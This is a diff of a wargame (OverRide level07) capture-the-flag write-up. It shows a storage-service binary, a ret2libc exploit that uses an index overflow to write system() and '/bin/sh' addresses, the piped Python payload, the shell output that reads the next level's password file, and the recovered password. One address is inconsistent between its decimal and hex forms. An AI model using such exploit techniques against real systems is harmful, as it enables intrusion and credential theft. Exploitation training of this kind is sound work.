@@ -1,17 +1,40 @@
 # Program behavior
 
-The binary prints a string and prompts for a user input two times. If Serial do not match Login nothing happens..
+It seems that programs runs some sort of simple storage service program it can write number to index, read number from index and quit. Those all also three avaliable commands. We can see that some index are reserved to be written in by will but read works on all of them.
 
 ```bash
-level06@OverRide:~$ ./level06 
-***********************************
-*		level06		  *
-***********************************
--> Enter Login: 0
-***********************************
-***** NEW ACCOUNT DETECTED ********
-***********************************
--> Enter Serial: 0
+level07@OverRide:~$ ./level07 
+----------------------------------------------------
+  Welcome to wil's crappy number storage service!   
+----------------------------------------------------
+ Commands:                                          
+    store - store a number into the data storage    
+    read  - read a number from the data storage     
+    quit  - exit the program                        
+----------------------------------------------------
+   wil has reserved some storage :>                 
+----------------------------------------------------
+
+Input command: store
+ Number: 12
+ Index: 1
+ Completed store command successfully
+Input command: store 22
+ Number: 22
+ Index: 3
+ *** ERROR! ***
+   This index is reserved for wil!
+ *** ERROR! ***
+Input command: read 
+ Index: 1
+ Number at data[1] is 12
+ Completed read command successfully
+Input command: read    
+ Index: 3
+ Number at data[3] is 0
+ Completed read command successfully
+Input command: quit
+
 ```
 
 # Static analysis 
@@ -460,14 +483,14 @@ To scan all libraries globally, start at the lowest library address `(0xb7e2c000
 Address used:
 
 ```text
-0xf7fd3b74
+0xf7f897ec
 ```
 
 ## Sumaray
 
 So we want to write system() address 4159090384 (0xf7e6aed0)  at index 1073741824(114 + 0x40000000)
 For index 115 we don't care about since that a space for return value.
-At index 116 we give system() the first parameter which is "bin/sh" address 4160568180(0xf7fd3b74).
+At index 116 we give system() the first parameter which is "bin/sh" address 4160568180(0xf7f897ec).
 
 So we assemble the payload:
 ``` bash
@@ -475,7 +498,7 @@ So we assemble the payload:
 input_store = "store"
 input114_1 = "4159090384"
 input114_2 = "1073741938"
-input116_1 = "4160568180"
+input116_1 = "4160264172"
 input116_2 = "116"
 input_quit = "quit"
 for v in [input_store, input114_1, input114_2, input_store, input116_1, input116_2, input_quit]:
@@ -487,24 +510,40 @@ for v in [input_store, input114_1, input114_2, input_store, input116_1, input116
 # Exploit
 
 ```bash
-level06@OverRide:~$ ./level06 
-***********************************
-*        level06          *
-***********************************
--> Enter Login: 000000
-***********************************
-***** NEW ACCOUNT DETECTED ********
-***********************************
--> Enter Serial: 6231529
-Authenticated!
-$ cat /home/users/level07/.pass
-GbcPDRgsFK77LNnnuh7QyFYA2942Gp8yKj9KrWD8
-$ exit
+level07@OverRide:~$ (python -c 'import sys, time
+input_store = "store"
+input114_1 = "4159090384"
+input114_2 = "1073741938"
+input116_1 = "4160264172"
+input116_2 = "116"
+input_quit = "quit"
+for v in [input_store, input114_1, input114_2, input_store, input116_1, input116_2, input_quit]:                                                                    sys.stdout.write(v + "\n")
+    sys.stdout.flush()
+    time.sleep(0.5)'; cat) | ./level07
+----------------------------------------------------
+  Welcome to wil's crappy number storage service!   
+----------------------------------------------------
+ Commands:                                          
+    store - store a number into the data storage    
+    read  - read a number from the data storage     
+    quit  - exit the program                        
+----------------------------------------------------
+   wil has reserved some storage :>                 
+----------------------------------------------------
+
+Input command:  Number:  Index:  Completed store command successfully
+Input command:  Number:  Index:  Completed store command successfully
+cat backups/home/users/level07/.pass        
+cat: backups/home/users/level07/.pass: Permission denied
+cat backups/home/users/level08/.pass
+cat: backups/home/users/level08/.pass: Permission denied
+cat /home/users/level08/.pass       
+7WJ6jFBzrcjEYXudxnM3kdW7n3qyxR6tk2xGrkSC
 ```
 
 
 # Pass
 
 ```
-GbcPDRgsFK77LNnnuh7QyFYA2942Gp8yKj9KrWD8
+7WJ6jFBzrcjEYXudxnM3kdW7n3qyxR6tk2xGrkSC
 ```
